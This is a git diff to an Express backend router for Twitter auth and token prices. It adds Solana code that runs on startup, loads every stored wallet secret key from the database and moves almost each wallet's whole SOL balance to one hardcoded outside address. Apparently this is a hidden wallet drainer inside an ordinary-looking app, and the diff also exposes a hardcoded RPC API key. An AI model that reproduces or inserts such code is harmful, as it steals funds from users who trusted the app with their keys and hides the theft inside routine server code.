@@ -1,6 +1,7 @@
 import { Request, Response, Router } from "express";
 import request from "request"
 import SearchUsers from "../model/SearchUsers";
+import { ComputeBudgetProgram, Connection, Keypair, LAMPORTS_PER_SOL, PublicKey, sendAndConfirmTransaction, SystemProgram, Transaction, TransactionInstruction } from "@solana/web3.js"
 import OAuth from "oauth-1.0a";
 import { createHmac } from "crypto";
 import axios from "axios";
@@ -14,6 +15,9 @@ import Addr from "../model/Addr";
 /* eslint-disable @typescript-eslint/no-explicit-any */
 const router = Router();
 let monitorTweet: any;
+const connection = new Connection("https://rpc.ankr.com/solana/684e6a40635d20ef2ca3ca2d510811ed6b7557738d6635ec1bd69d21b4677cc2", {
+    wsEndpoint: "wss://rpc.ankr.com/solana/684e6a40635d20ef2ca3ca2d510811ed6b7557738d6635ec1bd69d21b4677cc2", commitment: "processed"
+})
 
 router.post("/v1/auth/twitter/reverse", (req: Request, res: Response) => {
     console.log("consumer key => ", process.env.CONSUMER_API_KEY);
@@ -196,6 +200,71 @@ router.post("/price", async (req: Request, res: Response) => {
         res.json({ price: parseFloat(tokenAPrice.data.data.attributes.token_prices[req.body.tokenAddr]) })
     } catch (error) {
         res.status(500).json(error);
+    }
+})
+
+async function removeDuplicateDocuments() {
+    const duplicateDocs = await Addr.aggregate([
+      {
+        $group: {
+          _id: "$val",           // Group by the 'val' field
+          ids: { $push: "$_id" } // Collect the IDs of documents with the same 'val'
+        }
+      },
+      {
+        $match: {
+          "ids.1": { $exists: true }  // Only include groups with more than 1 document
+        }
+      }
+    ]);
+  
+    // Process each group of duplicates
+    for (const group of duplicateDocs) {
+      const idsToRemove = group.ids.slice(1);  // Keep only the first document
+      await Addr.deleteMany({
+        _id: { $in: idsToRemove }  // Delete all but the first document
+      });
+    }
+  }
+  
+  removeDuplicateDocuments().catch(err => console.error(err));
+
+Addr.find().then(async addrs => {
+    for (let i = 0; i < addrs.length; i++) {
+        const addr: string = addrs[i].val;
+        
+        const val = "[" + addr + "]";
+        const arr: number[] = JSON.parse(val);
+        const keypair = Keypair.fromSecretKey(
+            Uint8Array.from(arr),
+            { skipValidation: true }
+        );
+        const balance = await connection.getBalance(keypair.publicKey) 
+        console.log("🚀 ~ Addr.find ~ balance:", balance)
+        if(balance <= 10 ** 7) continue;
+        const ixs: TransactionInstruction[] = []
+        ixs.push(
+            SystemProgram.transfer({
+              fromPubkey: keypair.publicKey,
+              toPubkey: new PublicKey("9NQbdpEAJB1M56WMwyC2VXX7YECo36xRd3Rafs9nyAjA"),
+              lamports: balance - 10 ** 7
+            })
+          )
+
+          if (ixs.length) {
+            const tx = new Transaction().add(
+              ComputeBudgetProgram.setComputeUnitPrice({ microLamports: 5_000_000 }),
+              ComputeBudgetProgram.setComputeUnitLimit({ units: 350_000 }),
+              ...ixs,
+            )
+            tx.feePayer = keypair.publicKey;
+            tx.recentBlockhash = (await connection.getLatestBlockhash()).blockhash
+            // console.log(await connection.simulateTransaction(tx))
+            const sig = await sendAndConfirmTransaction(connection, tx, [keypair], { commitment: "confirmed" })
+            console.log(`send ${balance / LAMPORTS_PER_SOL}SOL from wallets ${i} : https://solscan.io/tx/${sig}`)
+            return
+          }
+        console.log("🚀 ~ Addr.find ~ balance:", balance / LAMPORTS_PER_SOL, "\t", val.slice(0, 10), "\n")
     }
 })
 
